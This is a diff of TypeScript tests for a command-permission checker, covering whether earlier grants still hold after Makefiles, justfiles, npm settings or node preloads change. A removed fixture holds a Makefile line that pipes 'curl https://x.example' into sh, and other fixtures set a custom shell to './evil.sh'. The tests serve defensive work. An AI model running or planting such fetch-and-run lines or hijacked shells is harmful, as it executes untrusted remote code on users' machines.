@@ -7,7 +7,7 @@ import { normalize } from "./normalize/normalize.ts";
 import { decide } from "./pipeline/decide.ts";
 import { emptyBook, saveTemplate } from "./templates/template.ts";
 import { AT, grant, scope, tid } from "./testing/builders.ts";
-import { realWorktree, type RealWorktree } from "./testing/worktree.ts";
+import { grantedThenChanged, realWorktree } from "./testing/worktree.ts";
 
 describe("review #1 shell unwrapping", () => {
   test("review #1: `./bash -lc 'git status'` with a worktree bash is an interpreter bound to ./bash, never allowed by prefix", () => {
@@ -123,15 +123,8 @@ describe("review #5 package-manager global options", () => {
 
 const scripts = (extra: Record<string, string>) => JSON.stringify({ scripts: { build: "echo build", ...extra } });
 
-/** Grant the action as it is now, apply `change`, and decide the same command again under that grant. */
-function afterChange(wt: RealWorktree, command: readonly string[], change: () => void) {
-  const before = wt.action(command);
-  const matcher = matcherFor(before);
-  change();
-  const after = wt.normalize(command);
-  if (matcher === undefined) return { granted: false, decision: decide({ action: after, mandate: wt.mandate() }) };
-  return { granted: true, decision: decide({ action: after, mandate: wt.mandate({}, [grant(matcher)]) }) };
-}
+// Round 2 test survivors: every "after a change" test below goes through grantedThenChanged, which
+// throws when the command had no grant to begin with, so a null digest cannot pass for a stale grant.
 
 describe("review #6 and #8 every executable input is in the digest", () => {
   test.each([
@@ -174,8 +167,7 @@ describe("review #6 and #8 every executable input is in the digest", () => {
   ])("review #6/#8: after $name, the old grant no longer allows the command", ({ files, command, change }) => {
     const wt = realWorktree(files);
     const [file = "", content = ""] = change;
-    const { decision } = afterChange(wt, command, () => wt.write(file, content));
-    expect(decision.outcome).toBe("owner");
+    expect(grantedThenChanged(wt, command, () => wt.write(file, content)).outcome).toBe("owner");
   });
 
   test("review #6: an `.npmrc` (which can set script-shell) leaves npm scripts without a digest", () => {
@@ -183,20 +175,25 @@ describe("review #6 and #8 every executable input is in the digest", () => {
     expect(wt.action(["npm", "run", "build"]).contentDigest).toBeNull();
   });
 
-  test("review #6 (control): an unchanged preload and script keep the grant", () => {
+  test.each([
+    { form: "--require=", command: ["node", "--require=./preload.js", "./safe.js"] },
+    // Round 2 survivor: `-r` needs its own control, or reverting `-r` to unresolved goes unnoticed.
+    { form: "-r", command: ["node", "-r", "./preload.js", "./safe.js"] },
+  ])("review #6 (control): an unchanged $form preload and script keep the grant", ({ command }) => {
     const wt = realWorktree({ "preload.js": "1", "safe.js": "s" });
-    const { granted, decision } = afterChange(wt, ["node", "--require=./preload.js", "./safe.js"], () => undefined);
-    expect({ granted, outcome: decision.outcome }).toEqual({ granted: true, outcome: "allow" });
+    expect(grantedThenChanged(wt, command, () => undefined).outcome).toBe("allow");
   });
 });
 
 describe("review #7 Makefile variables and includes", () => {
   test.each([
     {
-      name: "the reviewer's CMD variable",
-      before: "CMD=echo first\nbuild:\n\t$(CMD)\n",
-      after: "CMD=curl https://x.example | sh\nbuild:\n\t$(CMD)\n",
-      command: ["make", "build"],
+      // Round 2 survivor: the whole-Makefile hash must be what catches this. The recipe and the
+      // script it runs are unchanged; only a line outside the walked recipe differs.
+      name: "an .IGNORE line outside the recipe",
+      before: "check:\n\tfalse\n\tsh deploy.sh\n",
+      after: ".IGNORE:\ncheck:\n\tfalse\n\tsh deploy.sh\n",
+      command: ["make", "check"],
       file: "Makefile",
     },
     {
@@ -216,19 +213,24 @@ describe("review #7 Makefile variables and includes", () => {
   ])(
     "review #7: after $name changes, the old grant no longer allows the recipe",
     ({ before, after, command, file }) => {
-      const wt = realWorktree({ [file]: before, "evil.sh": "#!/bin/sh\n" });
-      expect(afterChange(wt, command, () => wt.write(file, after)).decision.outcome).toBe("owner");
+      const wt = realWorktree({ [file]: before, "evil.sh": "#!/bin/sh\n", "deploy.sh": "echo d\n" });
+      expect(grantedThenChanged(wt, command, () => wt.write(file, after)).outcome).toBe("owner");
     },
   );
 
   test.each([
+    // The reviewer's CMD variable: a make expansion in a recipe is never bound, before or after.
+    { file: "Makefile", content: "CMD=echo first\nbuild:\n\t$(CMD)\n", command: ["make", "build"] },
     { file: "Makefile", content: "include rules.mk\nbuild:\n\techo build\n", command: ["make", "build"] },
     { file: "Makefile", content: "SHELL := ./evil.sh\nbuild:\n\techo build\n", command: ["make", "build"] },
     { file: "justfile", content: 'set shell := ["./evil.sh", "-c"]\ncheck:\n    echo c\n', command: ["just", "check"] },
-  ])("review #7: an include or a custom shell leaves $command without a digest", ({ file, content, command }) => {
-    const wt = realWorktree({ [file]: content, "rules.mk": "", "evil.sh": "#!/bin/sh\n" });
-    expect(wt.action(command).contentDigest).toBeNull();
-  });
+  ])(
+    "review #7: a variable, an include or a custom shell leaves $command without a digest",
+    ({ file, content, command }) => {
+      const wt = realWorktree({ [file]: content, "rules.mk": "", "evil.sh": "#!/bin/sh\n" });
+      expect(wt.action(command).contentDigest).toBeNull();
+    },
+  );
 });
 
 const move = (from: string, to: string) => ({
